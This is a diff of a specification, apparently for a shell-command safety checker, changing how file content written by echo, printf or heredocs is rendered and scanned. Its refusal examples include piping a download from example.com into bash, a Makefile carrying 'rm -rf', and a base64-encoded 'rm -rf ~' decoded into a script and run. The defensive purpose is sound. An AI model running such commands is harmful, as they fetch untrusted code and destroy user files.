@@ -23,7 +23,7 @@ A readable producer is `echo` with literal arguments, no backslash and no option
 and `\t`; or `cat`/`tee` reading only a heredoc or here-string with no line-built expansion. The
 content of a path written only by readable producers SHALL be rendered byte-exact in line order and
 checked: with every rule when a shell executes it (with the stdin of the command that runs it, so `echo sh > s.sh; curl https://example.com/x | bash s.sh` is a program read from a pipe), with the Python call check when Python does; any
-other executor makes the line opaque (`script-written-in-line`).
+other executor makes the line opaque (`script-written-in-line`), and the rendered text (not only the producer's words) is what the delete-mention, privilege and decoder searches read, so `printf 'all:\n\trm -rf x\n' > Makefile; make` is refused.
 
 #### Scenario: Written by a decoder and run
 - **WHEN** the command is `echo cm0gLXJmIH4K | base64 -d > s.sh; bash s.sh`
